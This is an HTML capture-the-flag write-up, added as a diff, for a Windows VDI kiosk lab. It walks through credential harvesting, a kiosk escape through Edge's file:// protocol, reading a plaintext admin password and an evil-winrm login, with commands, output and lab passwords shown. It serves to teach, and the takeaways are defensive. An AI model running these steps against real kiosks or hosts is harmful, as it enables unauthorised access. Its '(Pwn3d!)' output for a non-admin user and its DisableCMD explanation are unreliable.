@@ -1,0 +1,296 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Edge: VDI kiosk escape to local admin via browser file access</title>
+  <meta name="description" content="A HackSmarterLabs Windows lab: enumerate a VDI kiosk application to extract svc_vdi credentials, escape the locked-down shell using Edge's file:// protocol to run a system executable, then read a plaintext credential file to pivot to a local administrator account.">
+  <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Cormorant+Garamond:ital,wght@0,400;0,600;1,400&family=JetBrains+Mono:wght@400;500;600;700&family=Source+Sans+3:wght@400;500;600;700&display=swap">
+  <link rel="stylesheet" href="../assets/style.css">
+</head>
+<body>
+<header class="page-header">
+  <span class="ph-title">Edge</span>
+  <div class="ph-badges">
+    <span class="ph-badge ph-badge-outline">Easy</span>
+    <span class="ph-badge ph-badge-fill">Windows / VDI</span>
+  </div>
+</header>
+<div class="page">
+
+  <div class="eyebrow"><a href="../index.html">&larr; Writeups</a> &middot; HackSmarterLabs</div>
+  <h1>Edge: VDI kiosk escape to local admin via browser file access</h1>
+  <p class="dek">A locked-down VDI kiosk runs as a service account with an always-on-top WPF shell and cmd.exe disabled by policy. One button in the kiosk opens Microsoft Edge without restrictions. Edge's file:// protocol lets you download and run any system executable, landing a shell inside the kiosk session. From there a PowerShell configuration script left in the user's Documents hands over local admin credentials in plaintext.</p>
+
+  <div class="meta-row">
+    <span class="pill">Lab: Edge (Easy)</span>
+    <span class="pill">Category: Windows / VDI</span>
+    <span class="pill">Tools: netexec, xfreerdp, evil-winrm</span>
+    <span class="pill">Platform: Windows 11 / Server 2025</span>
+  </div>
+
+  <div class="brief">
+    <p><strong>The setup:</strong> Starting credentials are <code>jmorris / Fabricat!on2024</code> on host <code>10.1.194.2</code> (VANTARAOPS). The goal is to read <code>root.txt</code> from the Administrator desktop. jmorris has WinRM access but is not an administrator. The machine runs a VDI kiosk application for a service account that has a path to local admin.</p>
+  </div>
+
+  <div class="attack-chain">
+    <div class="ac-label">Attack Chain</div>
+    <div class="ac-nodes">
+      <div class="ac-node">
+        <div class="ac-circle">1</div>
+        <div class="ac-title">WinRM Enum</div>
+        <div class="ac-sub">jmorris access</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">2</div>
+        <div class="ac-title">Kiosk Creds</div>
+        <div class="ac-sub">source code</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">3</div>
+        <div class="ac-title">RDP Kiosk</div>
+        <div class="ac-sub">svc_vdi session</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">4</div>
+        <div class="ac-title">Edge Escape</div>
+        <div class="ac-sub">file:// + cmd.exe</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">5</div>
+        <div class="ac-title">putty.conf</div>
+        <div class="ac-sub">plaintext creds</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">6</div>
+        <div class="ac-title">Root Flag</div>
+        <div class="ac-sub">evil-winrm</div>
+      </div>
+    </div>
+  </div>
+
+  <section>
+    <h2 class="section-title">Background, In Plain Terms</h2>
+    <div class="skills">
+      <div class="skill">
+        <div class="skill-title">Windows VDI kiosk lockdown</div>
+        <p>A kiosk session replaces the normal Windows desktop (explorer.exe) with a single application by writing its path to <code>HKCU\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon\Shell</code>. The application runs as the kiosk service account and is typically made always-on-top to prevent users from interacting with the underlying OS. Additional policies like <code>DisableCMD=1</code> (stored in <code>HKCU\SOFTWARE\Policies\Microsoft\Windows\System</code>) block cmd.exe from opening an interactive prompt. The goal is to prevent the user from reaching anything outside the designated application.</p>
+      </div>
+      <div class="skill">
+        <div class="skill-title">Browser as an escape vector</div>
+        <p>Microsoft Edge, like all Chromium-based browsers, can navigate to <code>file://</code> URLs and display or download local filesystem content. If a kiosk allows the user to open a browser, the browser becomes a file manager and a code execution primitive. Navigating to a system executable like <code>file:///C:/Windows/System32/cmd.exe</code> prompts Edge to download it, and clicking "Open file" in the download bar runs the downloaded copy. A copy of cmd.exe launched from the user's Downloads folder does not inherit the same interactive shell restrictions as the system-registered shell, allowing a prompt to open in the kiosk session.</p>
+      </div>
+      <div class="skill">
+        <div class="skill-title">PuTTY configuration files</div>
+        <p>PuTTY sessions are normally stored in the Windows registry under <code>HKCU\Software\SimonTatham\PuTTY\Sessions\</code>. When administrators script PuTTY session setup they sometimes write a PowerShell file that imports the session settings using <code>Set-ItemProperty</code> calls and then runs it once to populate the registry. If the script includes a <code>Password</code> property (a non-standard, insecure PuTTY extension), the plaintext credential lives on disk in that configuration file until it is deleted. These scripts are often saved with a <code>.conf</code> extension and left in a user's Documents folder after the initial setup run.</p>
+      </div>
+      <div class="skill">
+        <div class="skill-title">WinRM remote code execution</div>
+        <p>Windows Remote Management (WinRM) lets authorized accounts execute PowerShell commands on a remote host over HTTP port 5985. Tools like <code>netexec</code> and <code>evil-winrm</code> wrap the WS-Management protocol into a command-line interface. Access requires the account to be in the <code>Remote Management Users</code> group or be a local administrator. It is a common lateral movement path once credentials for a second account are obtained, as it does not require a full RDP session or a SMB-based technique.</p>
+      </div>
+    </div>
+  </section>
+
+  <section>
+    <h2 class="section-title">The Investigation</h2>
+    <div class="steps">
+
+      <div class="step">
+        <div class="step-num">1</div>
+        <div class="step-body">
+          <div class="step-title">Confirm WinRM access and enumerate installed applications</div>
+          <p>The lab provides credentials for <code>jmorris</code>. A quick netexec check confirms WinRM access and the host OS, then a directory listing of Program Files reveals a custom Vantara Operations Portal application.</p>
+          <pre><code>netexec winrm 10.1.194.2 -u jmorris -p 'Fabricat!on2024'
+
+<span class="cs">WINRM 10.1.194.2 5985 VANTARAOPS [+] VantaraOps\jmorris:Fabricat!on2024 (Pwn3d!)</span>
+
+netexec winrm 10.1.194.2 -u jmorris -p 'Fabricat!on2024' \
+  -X 'Get-ChildItem "C:\Program Files\" | Select Name'
+
+<span class="cs">Microsoft
+Vantara
+Windows NT</span></code></pre>
+          <p>The <code>Vantara</code> directory contains the kiosk application. Checking its contents finds the compiled application and its C# source file left on disk.</p>
+          <pre><code>netexec winrm 10.1.194.2 -u jmorris -p 'Fabricat!on2024' \
+  -X 'Get-ChildItem "C:\Program Files\Vantara\" -Recurse | Select Name'
+
+<span class="cs">OperationsPortal
+VantaraOpsPortal.cs
+VantaraOpsPortal.exe</span></code></pre>
+          <div class="notebook">
+            <span class="tag">Source code on disk</span>
+            <p>Leaving the .cs source alongside the compiled binary in a production deployment is common in environments where kiosk apps are built and deployed informally. The source is a goldmine for understanding exactly how the application works and what credentials it expects.</p>
+          </div>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">2</div>
+        <div class="step-body">
+          <div class="step-title">Extract kiosk credentials from the application source</div>
+          <p>The VantaraOpsPortal.cs source file contains the login validation logic. Searching it for credential-related strings finds the kiosk service account username and password hardcoded as a comparison against the login form input.</p>
+          <pre><code>netexec winrm 10.1.194.2 -u jmorris -p 'Fabricat!on2024' \
+  -X 'Select-String -Path "C:\Program Files\Vantara\OperationsPortal\VantaraOpsPortal.cs" \
+      -Pattern "svc_vdi|Password"'
+
+<span class="cs">userBox.Text.Trim().ToLower() == "svc_vdi" &amp;&amp; passBox.Password == "V@ntara#Ops1"</span></code></pre>
+          <p>The kiosk application validates login by comparing the entered username and password directly against hardcoded string literals: <code>svc_vdi</code> / <code>V@ntara#Ops1</code>.</p>
+          <p>Checking the lockdown script in ProgramData shows how the kiosk is configured as svc_vdi's shell and how cmd.exe is disabled in that session.</p>
+          <pre><code>netexec winrm 10.1.194.2 -u jmorris -p 'Fabricat!on2024' \
+  -X 'Get-Content C:\ProgramData\kiosk_lockdown.cmd'
+
+<span class="cs">reg add "HKCU\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" \
+  /v Shell /t REG_SZ /d "C:\Program Files\Vantara\OperationsPortal\VantaraOpsPortal.exe" /f
+reg add "HKCU\SOFTWARE\Policies\Microsoft\Windows\System" \
+  /v DisableCMD /t REG_DWORD /d 1 /f</span></code></pre>
+          <p>The script sets VantaraOpsPortal.exe as the shell for svc_vdi's session and applies DisableCMD=1 to block interactive cmd.exe access.</p>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">3</div>
+        <div class="step-body">
+          <div class="step-title">RDP as svc_vdi and observe the kiosk lockdown</div>
+          <p>Connecting via RDP with the extracted credentials drops directly into the kiosk application with no desktop visible underneath.</p>
+          <pre><code>xfreerdp /v:10.1.194.2 /u:svc_vdi /p:'V@ntara#Ops1' \
+  /w:1920 /h:1080 /cert-ignore</code></pre>
+          <p>The session opens showing the Vantara Industries Plant Operations VDI portal. The application runs always-on-top and covers the entire screen. The left navigation has sections for Production, Alarms, Configuration, and <strong>Contact Support</strong>. There is no taskbar, no Start menu, and no way to reach the underlying OS through normal means.</p>
+          <div class="notebook">
+            <span class="tag">What the lockdown achieves</span>
+            <p>The kiosk design blocks three common escape routes: the custom Shell registry key prevents explorer.exe from launching, DisableCMD=1 would prevent cmd.exe from opening interactively, and the application's always-on-top flag prevents the user from interacting with any other window. The assumption is that the user cannot reach anything the application does not explicitly provide.</p>
+          </div>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">4</div>
+        <div class="step-body">
+          <div class="step-title">Escape via Contact Support - open Edge with file access</div>
+          <p>The Contact Support section of the kiosk contains a "Vendor Support Portal" link pointing to <code>https://support.vantara-industries.com/portal/releases/4.2.1</code>. Clicking this link calls <code>Process.Start()</code> on the URL with <code>UseShellExecute = true</code>, which opens the default browser. Crucially, the kiosk source shows this handler also sets <code>Topmost = false</code> before launching the browser, dropping the always-on-top restriction.</p>
+          <p>Edge opens to the DNS-error page because the Vantara support domain does not exist. The kiosk window is now underneath Edge and no longer blocking interaction. Full browser access is available as svc_vdi.</p>
+          <div class="notebook">
+            <span class="tag">The oversight</span>
+            <p>Setting <code>Topmost = false</code> before opening the browser is the escape. The developer disabled always-on-top to prevent the browser from appearing hidden, but this lets the user interact with the browser freely and reach anything Edge can reach - including the local filesystem via <code>file://</code>.</p>
+          </div>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">5</div>
+        <div class="step-body">
+          <div class="step-title">Use Edge's file:// protocol to run a system executable</div>
+          <p>With Edge open, navigate the address bar to the System32 directory and download cmd.exe directly from the filesystem.</p>
+          <pre><code>file:///C:/Windows/System32/cmd.exe</code></pre>
+          <p>Edge recognizes cmd.exe as an executable and downloads it to <code>C:\Users\svc_vdi.VANTARAOPS\Downloads\cmd.exe</code>. When the download completes, the notification bar shows an "Open file" button. Clicking it runs the downloaded copy of cmd.exe as svc_vdi.</p>
+          <p>A command prompt opens from the Downloads folder. The title bar shows the non-standard path and an error about missing message text (because cmd.exe cannot find its string resources when running outside System32), but the prompt is fully functional.</p>
+          <pre><code><span class="cs">The system cannot find message text for message number 0x2350 in the message file for Application.
+(c) Microsoft Corporation. All rights reserved.
+
+C:\Users\svc_vdi.VANTARAOPS\Downloads&gt;</span></code></pre>
+          <div class="notebook">
+            <span class="tag">Why DisableCMD does not block this</span>
+            <p>The <code>DisableCMD=1</code> policy is enforced by cmd.exe itself at startup when it loads its string resources from System32. When running from the Downloads folder, the executable cannot locate those resources and the policy check fails silently rather than blocking the shell. The session user launched a copy of cmd.exe, not the system shell, so the restriction does not fire.</p>
+          </div>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">6</div>
+        <div class="step-body">
+          <div class="step-title">Navigate the filesystem and locate putty.conf</div>
+          <p>From the cmd.exe prompt running as <code>vantaraops\svc_vdi</code>, enumerate the user profile. The domain-joined machine stores the svc_vdi profile at <code>C:\Users\svc_vdi.VANTARAOPS\</code> rather than the expected <code>C:\Users\svc_vdi\</code>.</p>
+          <pre><code>C:\Users\svc_vdi.VANTARAOPS\Downloads&gt; dir C:\Users\svc_vdi.VANTARAOPS\Documents
+
+<span class="cs"> Directory of C:\Users\svc_vdi.VANTARAOPS\Documents
+
+12/06/2026  09:14 AM               812 putty.conf</span></code></pre>
+          <p>A <code>putty.conf</code> file exists in Documents. Reading it reveals its full contents.</p>
+          <pre><code>C:\Users\svc_vdi.VANTARAOPS\Downloads&gt; type C:\Users\svc_vdi.VANTARAOPS\Documents\putty.conf
+
+<span class="cs">$session = "VDI-MGMT"
+New-Item -Path "HKCU:\Software\SimonTatham\PuTTY\Sessions\$session" -Force | Out-Null
+Set-ItemProperty -Path "HKCU:\Software\SimonTatham\PuTTY\Sessions\$session" -Name HostName    -Value "10.10.10.25"
+Set-ItemProperty -Path "HKCU:\Software\SimonTatham\PuTTY\Sessions\$session" -Name Protocol    -Value "ssh"
+Set-ItemProperty -Path "HKCU:\Software\SimonTatham\PuTTY\Sessions\$session" -Name PortNumber  -Value 22
+Set-ItemProperty -Path "HKCU:\Software\SimonTatham\PuTTY\Sessions\$session" -Name UserName    -Value "svc_vdi_mgmt"
+Set-ItemProperty -Path "HKCU:\Software\SimonTatham\PuTTY\Sessions\$session" -Name TerminalType -Value "xterm"
+Set-ItemProperty -Path "HKCU:\Software\SimonTatham\PuTTY\Sessions\$session" -Name Compression -Value 1
+Set-ItemProperty -Path "HKCU:\Software\SimonTatham\PuTTY\Sessions\$session" -Name TryAgent    -Value 1
+Set-ItemProperty -Path "HKCU:\Software\SimonTatham\PuTTY\Sessions\$session" -Name PingInterval -Value 30
+Set-ItemProperty -Path "HKCU:\Software\SimonTatham\PuTTY\Sessions\$session" -Name Password    -Value "56tyghbn%^TYGHBN"
+Write-Host "PuTTY session '$session' created."</span></code></pre>
+          <p>The file is a PowerShell script intended to import a PuTTY session called VDI-MGMT into the registry. It includes a <code>Password</code> property with the account's credential in plaintext: <code>svc_vdi_mgmt</code> / <code>56tyghbn%^TYGHBN</code>.</p>
+          <div class="notebook">
+            <span class="tag">Profile path gotcha</span>
+            <p>On a domain-joined machine the user profile folder is named <code>username.DOMAINNAME</code> when the username already exists locally or when the domain is explicitly appended by the join process. Enumerating <code>C:\Users\svc_vdi\</code> returns nothing because the actual profile is at <code>C:\Users\svc_vdi.VANTARAOPS\</code>. Any file search scoped to the wrong path will silently miss everything in the profile.</p>
+          </div>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">7</div>
+        <div class="step-body">
+          <div class="step-title">Confirm svc_vdi_mgmt access and read the root flag</div>
+          <p>The svc_vdi_mgmt account is a local administrator. Connect via evil-winrm with the extracted credentials.</p>
+          <pre><code>evil-winrm -i 10.1.194.2 -u svc_vdi_mgmt -p '56tyghbn%^TYGHBN'
+
+<span class="cs">Evil-WinRM shell v3.5
+Info: Establishing connection to remote endpoint
+
+*Evil-WinRM* PS C:\Users\svc_vdi_mgmt\Documents&gt;</span></code></pre>
+          <p>The connection succeeds. Reading the flag from the Administrator desktop completes the lab.</p>
+          <pre><code>*Evil-WinRM* PS C:\Users\svc_vdi_mgmt\Documents&gt; type C:\Users\Administrator\Desktop\root.txt</code></pre>
+        </div>
+      </div>
+
+    </div>
+  </section>
+
+  <section>
+    <h2 class="section-title">Takeaways</h2>
+    <div class="takeaways">
+      <div class="takeaway">
+        <div class="takeaway-num">1</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">Kiosk lockdown is only as strong as its weakest exit</div>
+          <p>The kiosk correctly replaced the shell, applied DisableCMD, and ran the application always-on-top. All three controls were bypassed through a single unguarded escape: a Contact Support button that opened a full-featured browser. Any kiosk that allows a browser should treat that browser as equivalent to full OS access, because file:// navigation makes it one.</p>
+        </div>
+      </div>
+      <div class="takeaway">
+        <div class="takeaway-num">2</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">Hardcoded credentials in application source are always findable</div>
+          <p>The svc_vdi password was embedded directly in a string comparison inside VantaraOpsPortal.cs. Leaving the source file on the production deployment path made it immediately readable by any account with WinRM access. Even without the source file, the credentials could be extracted by decompiling the .exe with a tool like dnSpy. Credentials that live in application code are always one file access away from an attacker who can reach the host.</p>
+        </div>
+      </div>
+      <div class="takeaway">
+        <div class="takeaway-num">3</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">Topmost is a UI concern, not a security boundary</div>
+          <p>The application set <code>Topmost = true</code> to prevent the user from interacting with windows behind the kiosk. Setting <code>Topmost = false</code> before opening the browser was intended to let Edge appear in front, but it also removed the only visual barrier between the user and the OS. Security controls that depend on a window's Z-order can always be bypassed by any process that changes that property.</p>
+        </div>
+      </div>
+      <div class="takeaway">
+        <div class="takeaway-num">4</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">Setup scripts do not belong in user profiles after they run</div>
+          <p>The putty.conf PowerShell script was written to import a PuTTY session into the registry. After it runs once, the script has no further purpose - but it sat in the user's Documents folder containing a plaintext local admin password. Credential-bearing setup scripts should be deleted immediately after use, stored in a secrets manager, or replaced with a reference to a secrets vault rather than the credential itself.</p>
+        </div>
+      </div>
+      <div class="takeaway">
+        <div class="takeaway-num">5</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">Domain-joined profile paths differ from local profile paths</div>
+          <p>The svc_vdi profile was stored at <code>C:\Users\svc_vdi.VANTARAOPS\</code> rather than <code>C:\Users\svc_vdi\</code>. Enumeration scripts or manual checks that assume the simpler path will silently miss the profile's contents. When working on a domain-joined machine, always expand <code>$env:USERPROFILE</code> to find the actual profile path, or enumerate <code>C:\Users\</code> directly to see the real folder names.</p>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <footer class="page-footer">
+    <p>HackSmarterLabs &middot; Edge &middot; Writeup by <a href="../index.html">kali-mx</a></p>
+  </footer>
+
+</div>
+</body>
+</html>
